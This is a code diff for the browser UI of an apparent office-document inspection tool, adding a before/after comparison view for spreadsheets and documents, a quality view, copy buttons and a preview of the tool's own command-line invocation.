+          }
+        }
+        if (diff.budget) {
+          addD("Tokens: " + String(diff.budget.returned_est_tokens || 0) + " / " + String(diff.budget.max_tokens || maxTokens), "");
+        }
+
+        const list = document.getElementById("diffChangesList");
+        list.textContent = "";
+        const changes = Array.isArray(diff.changes) ? diff.changes : [];
+        if (!diff.error && changes.length === 0) {
+          const box = document.createElement("div");
+          box.className = "finding info";
+          const t = document.createElement("div");
+          t.className = "finding-title";
+          t.textContent = UI.diff.noChanges;
+          box.appendChild(t);
+          list.appendChild(box);
+        } else {
+          for (let i = 0; i < changes.length; i += 1) {
+            const ch = changes[i];
+            const isHigh =
+              ch.kind === "formula_hardcoded_override" ||
+              Boolean(ch.introduced_error) ||
+              ch.kind === "sheet_removed" ||
+              ch.kind === "slide_removed";
+            const box = document.createElement("div");
+            box.className = "finding " + (isHigh ? "high" : "medium");
+            const t = document.createElement("div");
+            t.className = "finding-title";
+            t.textContent =
+              "[" +
+              String(ch.kind || "change") +
+              (ch.introduced_error ? " · INTRODUCED_ERROR" : "") +
+              " · " +
+              String(ch.anchor || "") +
+              "]";
+            box.appendChild(t);
+            const detailObj = {};
+            const keys = Object.keys(ch);
+            for (let k = 0; k < keys.length; k += 1) {
+              if (keys[k] !== "kind" && keys[k] !== "anchor") detailObj[keys[k]] = ch[keys[k]];
+            }
+            if (Object.keys(detailObj).length > 0) {
+              const d = document.createElement("div");
+              d.className = "finding-detail";
+              d.textContent = JSON.stringify(detailObj);
+              box.appendChild(d);
+            }
+            list.appendChild(box);
+          }
+        }
+
+        const safeBefore = String(diffBeforeName || "v1.xlsx").replace(/["\\\r\n]/g, "_");
+        const safeAfter = String(diffAfterName || "v2.xlsx").replace(/["\\\r\n]/g, "_");
+        let dCmd = 'npx --yes --package=github:Sophon-LLC/sophon-mcp#v1.4.0 sophon-ooxml-diff "' + safeBefore + '" "' + safeAfter + '" --max-tokens ' + maxTokens;
+        if (includeHidden) dCmd += " --include-hidden";
+        document.getElementById("diffCliPreview").textContent = dCmd;
+        document.getElementById("diffOutput").textContent = JSON.stringify(diff, null, 2);
+      }
+
       async function inspectAndRender(bytes, fileName, canary) {
         lastBytes = bytes;
         lastFileName = fileName;
@@ -1149,6 +1591,7 @@ claude plugin marketplace add Sophon-LLC/agent-plugins</code></pre>
         ctxAnchor = "";
         const report = await inspectOoxmlBytes(bytes, { fileName: fileName, canary: canary });
         renderReport(report);
+        await refreshQualityView();
 
         const stripEl = document.getElementById("ctxStripUnicode");
         const hiddenEl = document.getElementById("ctxIncludeHidden");
@@ -1202,6 +1645,78 @@ claude plugin marketplace add Sophon-LLC/agent-plugins</code></pre>
         await refreshContextView();
       });
       document.getElementById("ctxStripUnicode").addEventListener("change", function () { refreshContextView(); });
+      document.getElementById("qualityIncludeHidden").addEventListener("change", function () { refreshQualityView(); });
+      document.getElementById("copyQualityBtn").addEventListener("click", async function () {
+        if (!lastQuality) return;
+        const btn = document.getElementById("copyQualityBtn");
+        try {
+          if (navigator.clipboard && navigator.clipboard.writeText) {
+            await navigator.clipboard.writeText(JSON.stringify(lastQuality, null, 2));
+          }
+          btn.textContent = UI.quality.copiedBtn;
+          setTimeout(function () { btn.textContent = UI.quality.copyBtn; }, 1800);
+        } catch (_err) {
+          btn.textContent = UI.clipboardUnavailable;
+        }
+      });
+
+      const diffBeforeInput = document.getElementById("diffBeforeInput");
+      const diffAfterInput = document.getElementById("diffAfterInput");
+      document.getElementById("diffBeforeBtn").addEventListener("click", function () { diffBeforeInput.click(); });
+      document.getElementById("diffAfterBtn").addEventListener("click", function () { diffAfterInput.click(); });
+      diffBeforeInput.addEventListener("change", async function (ev) {
+        if (ev.target.files && ev.target.files[0]) {
+          const f = ev.target.files[0];
+          diffBeforeName = f.name;
+          diffBeforeBytes = new Uint8Array(await f.arrayBuffer());
+          document.getElementById("diffBeforeName").textContent = f.name;
+          await refreshDiffView();
+        }
+      });
+      diffAfterInput.addEventListener("change", async function (ev) {
+        if (ev.target.files && ev.target.files[0]) {
+          const f = ev.target.files[0];
+          diffAfterName = f.name;
+          diffAfterBytes = new Uint8Array(await f.arrayBuffer());
+          document.getElementById("diffAfterName").textContent = f.name;
+          await refreshDiffView();
+        }
+      });
+      document.getElementById("diffBudgetSelect").addEventListener("change", function () { refreshDiffView(); });
+      document.getElementById("diffIncludeHidden").addEventListener("change", function () { refreshDiffView(); });
+      document.getElementById("demoDiffXlsxBtn").addEventListener("click", async function () {
+        const pair = buildSyntheticDiffPair("xlsx-diff");
+        diffBeforeName = pair.beforeName;
+        diffAfterName = pair.afterName;
+        diffBeforeBytes = pair.beforeBytes;
+        diffAfterBytes = pair.afterBytes;
+        document.getElementById("diffBeforeName").textContent = pair.beforeName;
+        document.getElementById("diffAfterName").textContent = pair.afterName;
+        await refreshDiffView();
+      });
+      document.getElementById("demoDiffDocxBtn").addEventListener("click", async function () {
+        const pair = buildSyntheticDiffPair("docx-diff");
+        diffBeforeName = pair.beforeName;
+        diffAfterName = pair.afterName;
+        diffBeforeBytes = pair.beforeBytes;
+        diffAfterBytes = pair.afterBytes;
+        document.getElementById("diffBeforeName").textContent = pair.beforeName;
+        document.getElementById("diffAfterName").textContent = pair.afterName;
+        await refreshDiffView();
+      });
+      document.getElementById("copyDiffBtn").addEventListener("click", async function () {
+        if (!lastDiff) return;
+        const btn = document.getElementById("copyDiffBtn");
+        try {
+          if (navigator.clipboard && navigator.clipboard.writeText) {
+            await navigator.clipboard.writeText(JSON.stringify(lastDiff, null, 2));
+          }
+          btn.textContent = UI.diff.copiedBtn;
+          setTimeout(function () { btn.textContent = UI.diff.copyBtn; }, 1800);
+        } catch (_err) {
+          btn.textContent = UI.clipboardUnavailable;
+        }
+      });
 
       document.getElementById("copyCtxBtn").addEventListener("click", async function () {
         if (!lastContext) return;
